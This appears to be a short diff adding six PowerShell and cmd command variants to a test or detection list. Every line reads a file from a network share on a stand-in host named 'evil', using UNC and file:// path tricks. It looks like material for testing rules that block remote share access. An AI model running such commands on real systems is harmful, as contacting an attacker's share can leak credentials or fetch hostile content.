@@ -1,0 +1,6 @@
+dir \??\UNC\evil\share
+gc file://evil/share/x
+gc file:////evil/share/x
+type file://evil/share/x
+Get-Content -Path \\evil\share\x
+Get-Content -Path:\\evil\share\x
